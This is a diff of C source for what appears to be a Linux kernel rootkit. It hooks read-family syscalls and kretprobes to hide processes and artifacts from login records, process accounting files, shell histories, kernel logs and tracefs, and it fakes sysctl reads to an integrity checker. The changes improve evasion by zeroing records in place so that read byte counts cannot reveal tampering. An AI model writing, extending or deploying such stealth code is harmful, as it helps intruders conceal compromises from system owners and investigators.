@@ -1748,14 +1748,20 @@ static notrace bool nch_is_log_basename(const char *filename)
 
 static notrace bool nch_is_history_basename(const char *filename)
 {
-    return strcmp(filename, "bash_history") == 0 ||
-           strcmp(filename, "zsh_history") == 0 ||
-           strcmp(filename, "sh_history") == 0 ||
-           strcmp(filename, "python_history") == 0 ||
-           strcmp(filename, "lesshst") == 0 ||
-           strcmp(filename, "viminfo") == 0 ||
-           strcmp(filename, "mysql_history") == 0 ||
-           strcmp(filename, "psql_history") == 0;
+    const char *name = filename;
+
+    if (!name)
+        return false;
+    if (name[0] == '.')
+        name++;
+    return name_matches_family(name, "bash_history") ||
+           name_matches_family(name, "zsh_history") ||
+           name_matches_family(name, "sh_history") ||
+           name_matches_family(name, "python_history") ||
+           name_matches_family(name, "lesshst") ||
+           name_matches_family(name, "viminfo") ||
+           name_matches_family(name, "mysql_history") ||
+           name_matches_family(name, "psql_history");
 }
 
 static notrace bool nch_log_path_matches(struct file *file,
@@ -2233,40 +2239,55 @@ static notrace bool is_binary_record_file(const char *filename)
            name_matches_family(filename, "pacct");
 }
 
-/* Compact fixed-size binary records that reference a hidden/child PID or
+/* Neutralize fixed-size binary records that reference a hidden/child PID or
  * one of our artifacts.  The file's on-disk bytes are not changed; this is
- * the read-side view only.  Unknown/partial tails are preserved. */
+ * the read-side view only.  Matching records are zeroed in place so the
+ * returned byte count stays identical (no short-read oracle), and the buffer
+ * is aligned to the file offset so normal 4096-byte reads filter complete
+ * records.  Partial records at chunk edges are preserved. */
 static notrace size_t filter_binary_records(char *buf, size_t len,
-                                            const char *filename)
+                                            const char *filename, loff_t pos)
 {
-    size_t rec_size = 0, off = 0, out = 0;
-    int pid_off = -1, ppid_off = -1;
+    size_t rec_size = 0, off;
+    bool is_utmp = false, is_pacct = false;
 
     if (name_matches_family(filename, "wtmp") ||
         name_matches_family(filename, "utmp") ||
         name_matches_family(filename, "btmp")) {
         rec_size = 384;                 /* glibc struct utmp on x86 */
-        pid_off = 4;                    /* ut_pid */
+        is_utmp = true;
     } else if (name_matches_family(filename, "lastlog")) {
         rec_size = 292;                 /* struct lastlog: 4+32+256 */
     } else if (name_matches_family(filename, "pacct")) {
         rec_size = 64;                  /* struct acct / acct_v3 */
-        if (len >= 2 && (unsigned char)buf[1] == 3) {
-            pid_off = 16;               /* acct_v3.ac_pid */
-            ppid_off = 20;              /* acct_v3.ac_ppid */
-        }
+        is_pacct = true;
     } else if (name_matches_family(filename, "faillog")) {
         return len;                     /* opaque binary; never line-filter */
     } else {
         return len;
     }
-    if (!rec_size || len < rec_size || (len % rec_size) != 0)
+    if (!rec_size || len < rec_size)
         return len;
 
-    for (off = 0; off + rec_size <= len; off += rec_size) {
-        const char *rec = buf + off;
+    if (pos < 0)
+        pos = 0;
+    off = (size_t)((rec_size - ((size_t)pos % rec_size)) % rec_size);
+    if (off >= len)
+        return len;
+
+    for (; off + rec_size <= len; off += rec_size) {
+        char *rec = buf + off;
+        int pid_off = -1, ppid_off = -1;
         bool drop = false;
 
+        if (is_utmp) {
+            pid_off = 4;                /* ut_pid */
+        } else if (is_pacct && (unsigned char)rec[1] == 3) {
+            /* acct_v3 has pid/ppid; acct_v2 does not.  The version byte is
+             * per record (both layouts can coexist in one pacct file). */
+            pid_off = 16;               /* acct_v3.ac_pid */
+            ppid_off = 20;              /* acct_v3.ac_ppid */
+        }
         if (pid_off >= 0) {
             u32 pid = 0;
             memcpy(&pid, rec + pid_off, sizeof(pid));
@@ -2283,24 +2304,16 @@ static notrace size_t filter_binary_records(char *buf, size_t len,
         }
         if (!drop && binary_record_has_artifact(rec, rec_size))
             drop = true;
-        if (!drop) {
-            if (out != off)
-                memmove(buf + out, rec, rec_size);
-            out += rec_size;
-        }
+        if (drop)
+            memset(rec, 0, rec_size);
     }
-    if (off < len) {
-        size_t rem = len - off;
-        if (out != off)
-            memmove(buf + out, buf + off, rem);
-        out += rem;
-    }
-    return out;
+    return len;
 }
 
 notrace static ssize_t filter_buffer_content_gfp(char __user *user_buf,
                                                 ssize_t bytes_read, gfp_t gfp,
-                                                const char *filename) {
+                                                const char *filename,
+                                                loff_t pos) {
     char *kernel_buf, *total_buf, *filtered_buf, *line_start, *line_end;
     size_t filtered_len = 0, total_len;
     
@@ -2340,7 +2353,8 @@ notrace static ssize_t filter_buffer_content_gfp(char __user *user_buf,
     total_buf[total_len] = '\0';
 
     if (filename && is_binary_record_file(filename)) {
-        size_t new_len = filter_binary_records(total_buf, total_len, filename);
+        size_t new_len = filter_binary_records(total_buf, total_len, filename,
+                                               pos);
         if (new_len > 0 && copy_to_user(user_buf, total_buf, new_len)) {
             kvfree(kernel_buf);
             kvfree(total_buf);
@@ -2389,7 +2403,7 @@ notrace static ssize_t filter_buffer_content_gfp(char __user *user_buf,
     /* Preserve a trailing partial line at a read/chunk boundary.  Dropping
      * it made every read() of a filtered log return fewer bytes than the
      * file size — a content-independent byte-count oracle. */
-    if (*line_start) {
+    if (line_start < total_buf + total_len) {
         size_t rem = total_len - (size_t)(line_start - total_buf);
         if (!line_contains_sensitive_info(line_start) &&
             filtered_len + rem <= total_len) {
@@ -2420,10 +2434,11 @@ notrace static ssize_t filter_buffer_content_gfp(char __user *user_buf,
 
 notrace static ssize_t filter_buffer_content(char __user *user_buf,
                                              ssize_t bytes_read,
-                                             const char *filename)
+                                             const char *filename,
+                                             loff_t pos)
 {
     return filter_buffer_content_gfp(user_buf, bytes_read, GFP_KERNEL,
-                                     filename);
+                                     filename, pos);
 }
 
 notrace static ssize_t filter_kmsg_line(char __user *user_buf, ssize_t bytes_read) {
@@ -2469,7 +2484,7 @@ static notrace size_t filter_kernel_lines(char *buf, size_t len)
         *line_end = saved;
         line_start = line_end + 1;
     }
-    if (*line_start) {
+    if (line_start < buf + len) {
         size_t rem = len - (size_t)(line_start - buf);
         if (!line_contains_sensitive_info(line_start)) {
             if (out != (size_t)(line_start - buf))
@@ -2560,7 +2575,8 @@ static notrace ssize_t filter_special_kbuf(struct file *file, char *buf,
 static notrace ssize_t filter_iov_content(struct file *file,
                                           void __user *uiov, unsigned long iovcnt,
                                           ssize_t orig_res, bool is_kmsg,
-                                          bool compat, bool atomic)
+                                          bool compat, bool atomic,
+                                          loff_t pos)
 {
     void *iovbuf = NULL, *kbuf = NULL, *tmp = NULL;
     size_t total, esz, off = 0;
@@ -2656,7 +2672,8 @@ static notrace ssize_t filter_iov_content(struct file *file,
                 ret = (ssize_t)total;
             }
         } else if (is_binary_record_file(filename)) {
-            ret = (ssize_t)filter_binary_records((char *)kbuf, total, filename);
+            ret = (ssize_t)filter_binary_records((char *)kbuf, total,
+                                                 filename, pos);
         } else {
             ret = (ssize_t)filter_kernel_lines((char *)kbuf, total);
         }
@@ -2880,6 +2897,7 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
     const char *filename;
     bool is_kmsg, ftrace_disabled;
     ssize_t res = 0, orig_res;
+    loff_t pos;
     int fd;
     char __user *user_buf;
     size_t count;
@@ -2980,7 +2998,7 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
         fres = orig_read(regs);
         if (fres <= 0)
             return fres;
-        return filter_buffer_content(user_buf, fres, NULL);
+        return filter_buffer_content(user_buf, fres, NULL, 0);
     }
 
     if (should_blank_tracefs()) {
@@ -3182,6 +3200,7 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
         return res;
     }
 
+    pos = file->f_pos;
     fput(file);
     /* v6.15: if filtering removes every line of a chunk we must NOT
      * return 0 — cat/seq consumers treat 0 as EOF and stop, which made
@@ -3193,7 +3212,7 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
             orig_res = orig_read(regs);
             if (orig_res <= 0)
                 return orig_res;
-            res = filter_buffer_content(user_buf, orig_res, filename);
+            res = filter_buffer_content(user_buf, orig_res, filename, pos);
         } while (res == 0 && --retries > 0);
         return res;
     }
@@ -3204,6 +3223,7 @@ static notrace asmlinkage ssize_t hook_read_ia32(const struct pt_regs *regs) {
     const char *filename;
     bool is_kmsg, ftrace_disabled;
     ssize_t res = 0, orig_res;
+    loff_t pos;
     int fd;
     char __user *user_buf;
     size_t count;
@@ -3435,11 +3455,12 @@ static notrace asmlinkage ssize_t hook_read_ia32(const struct pt_regs *regs) {
         return res;
     }
 
+    pos = file->f_pos;
     fput(file);
     orig_res = orig_read_ia32(regs);
     if (orig_res <= 0)
         return orig_res;
-    return filter_buffer_content(user_buf, orig_res, filename);
+    return filter_buffer_content(user_buf, orig_res, filename, pos);
 }
 
 static notrace asmlinkage ssize_t hook_pread64(const struct pt_regs *regs) {
@@ -3447,6 +3468,7 @@ static notrace asmlinkage ssize_t hook_pread64(const struct pt_regs *regs) {
     const char *filename;
     bool is_kmsg;
     ssize_t res, orig_res;
+    loff_t pos = (loff_t)regs->r10;
     int fd = regs->di;
     char __user *user_buf = (char __user *)regs->si;
 
@@ -3610,7 +3632,7 @@ static notrace asmlinkage ssize_t hook_pread64(const struct pt_regs *regs) {
         fput(file);
         return orig_res;
     }
-    res = filter_buffer_content(user_buf, orig_res, filename);
+    res = filter_buffer_content(user_buf, orig_res, filename, pos);
     fput(file);
     return res;
 }
@@ -3620,6 +3642,7 @@ static notrace asmlinkage ssize_t hook_pread64_ia32(const struct pt_regs *regs) 
     const char *filename;
     bool is_kmsg;
     ssize_t res, orig_res;
+    loff_t pos = (loff_t)regs->r10;
     int fd = regs->bx;
     char __user *user_buf = (char __user *)regs->cx;
 
@@ -3781,7 +3804,7 @@ static notrace asmlinkage ssize_t hook_pread64_ia32(const struct pt_regs *regs) 
         fput(file);
         return orig_res;
     }
-    res = filter_buffer_content(user_buf, orig_res, filename);
+    res = filter_buffer_content(user_buf, orig_res, filename, pos);
     fput(file);
     return res;
 }
@@ -3839,7 +3862,8 @@ static notrace noinline asmlinkage ssize_t hook_preadv(const struct pt_regs *reg
 
     is_kmsg = is_kmsg_device(filename);
     filtered = filter_iov_content(file, iov, regs->dx, orig_res, is_kmsg,
-                                  false, false);
+                                  false, false,
+                                  lkrg_pos64(regs->r10, regs->r8));
     fput(file);
     return filtered;
 }
@@ -3906,7 +3930,8 @@ static notrace noinline asmlinkage ssize_t hook_preadv2(const struct pt_regs *re
 
     is_kmsg = is_kmsg_device(filename);
     filtered = filter_iov_content(file, iov, regs->dx, orig_res, is_kmsg,
-                                  false, false);
+                                  false, false,
+                                  lkrg_pos64(regs->r10, regs->r8));
     fput(file);
     return filtered;
 }
@@ -3970,7 +3995,8 @@ static notrace noinline asmlinkage ssize_t hook_preadv_ia32(const struct pt_regs
 
     is_kmsg = is_kmsg_device(filename);
     filtered = filter_iov_content(file, iov, regs->dx, orig_res, is_kmsg,
-                                  true, false);
+                                  true, false,
+                                  lkrg_pos64(regs->si, regs->di));
     fput(file);
     return filtered;
 }
@@ -4033,7 +4059,8 @@ static notrace noinline asmlinkage ssize_t hook_preadv2_ia32(const struct pt_reg
 
     is_kmsg = is_kmsg_device(filename);
     filtered = filter_iov_content(file, iov, regs->dx, orig_res, is_kmsg,
-                                  true, false);
+                                  true, false,
+                                  lkrg_pos64(regs->si, regs->di));
     fput(file);
     return filtered;
 }
@@ -4045,6 +4072,7 @@ static notrace noinline asmlinkage ssize_t hook_readv(const struct pt_regs *regs
     int fd = regs->di;
     struct iovec __user *iov = (struct iovec __user *)regs->si;
     ssize_t orig_res, filtered;
+    loff_t pos;
 
     if (!orig_readv || !iov)
         return -EFAULT;
@@ -4091,6 +4119,7 @@ static notrace noinline asmlinkage ssize_t hook_readv(const struct pt_regs *regs
         return orig_readv(regs);
     }
 
+    pos = file->f_pos;
     orig_res = orig_readv(regs);
     if (orig_res <= 0) {
         fput(file);
@@ -4099,7 +4128,7 @@ static notrace noinline asmlinkage ssize_t hook_readv(const struct pt_regs *regs
 
     is_kmsg = is_kmsg_device(filename);
     filtered = filter_iov_content(file, iov, regs->dx, orig_res, is_kmsg,
-                                  false, false);
+                                  false, false, pos);
     fput(file);
     return filtered;
 }
@@ -4111,6 +4140,7 @@ static notrace noinline asmlinkage ssize_t hook_readv_ia32(const struct pt_regs 
     int fd = regs->bx;
     struct iovec __user *iov = (struct iovec __user *)regs->cx;
     ssize_t orig_res, filtered;
+    loff_t pos;
 
     if (!orig_readv_ia32 || !iov)
         return -EFAULT;
@@ -4157,6 +4187,7 @@ static notrace noinline asmlinkage ssize_t hook_readv_ia32(const struct pt_regs 
         return orig_readv_ia32(regs);
     }
 
+    pos = file->f_pos;
     orig_res = orig_readv_ia32(regs);
     if (orig_res <= 0) {
         fput(file);
@@ -4165,7 +4196,7 @@ static notrace noinline asmlinkage ssize_t hook_readv_ia32(const struct pt_regs 
 
     is_kmsg = is_kmsg_device(filename);
     filtered = filter_iov_content(file, iov, regs->dx, orig_res, is_kmsg,
-                                  true, false);
+                                  true, false, pos);
     fput(file);
     return filtered;
 }
@@ -4401,6 +4432,7 @@ static int kret_read_ret(struct kretprobe_instance *ri,
     const char *filename;
     int err = 0;
     long new_len;
+    loff_t off;
 
     if (ret <= 0 || !d->buf || d->count < (size_t)ret)
         return 0;
@@ -4414,9 +4446,9 @@ static int kret_read_ret(struct kretprobe_instance *ri,
         regs->ax = -ENOENT;
         return 0;
     }
+    off = d->is_pread ? d->off :
+        (file->f_pos >= ret ? file->f_pos - (loff_t)ret : 0);
     {
-        loff_t off = d->is_pread ? d->off :
-            (file->f_pos >= ret ? file->f_pos - (loff_t)ret : 0);
         ssize_t lf = lkrg_sysctl_fake_read(file, d->buf, d->count, off);
         if (lf >= 0) {
             fput(file);
@@ -4527,7 +4559,7 @@ static int kret_read_ret(struct kretprobe_instance *ri,
     if (nch_tracefs_filter_obj(file, filename)) {
         bool is_kmsg = is_kmsg_device(filename);
         new_len = filter_buffer_content_gfp(d->buf, ret, GFP_ATOMIC,
-                                            filename);
+                                            filename, off);
         fput(file);
         if (new_len == 0 && is_kmsg) {
             /* /dev/kmsg readers (dmesg) read one record at a time; returning
@@ -4582,6 +4614,7 @@ static int kret_readv_ret(struct kretprobe_instance *ri,
     const char *filename;
     bool is_kmsg;
     ssize_t new_len;
+    loff_t off;
 
     if (ret <= 0 || !d->iov || d->iovcnt == 0)
         return 0;
@@ -4593,9 +4626,9 @@ static int kret_readv_ret(struct kretprobe_instance *ri,
         regs->ax = -ENOENT;
         return 0;
     }
+    off = d->is_pread ? d->off :
+        (file->f_pos >= ret ? file->f_pos - (loff_t)ret : 0);
     {
-        loff_t off = d->is_pread ? d->off :
-            (file->f_pos >= ret ? file->f_pos - (loff_t)ret : 0);
         ssize_t lf = lkrg_sysctl_fake_iov(file, d->iov, d->iovcnt, off, false);
         if (lf >= 0) {
             fput(file);
@@ -4610,7 +4643,7 @@ static int kret_readv_ret(struct kretprobe_instance *ri,
     }
     is_kmsg = is_kmsg_device(filename);
     new_len = filter_iov_content(file, d->iov, d->iovcnt, (ssize_t)ret,
-                                 is_kmsg, false, true);
+                                 is_kmsg, false, true, off);
     fput(file);
     if (new_len >= 0 && new_len != ret)
         regs->ax = new_len;
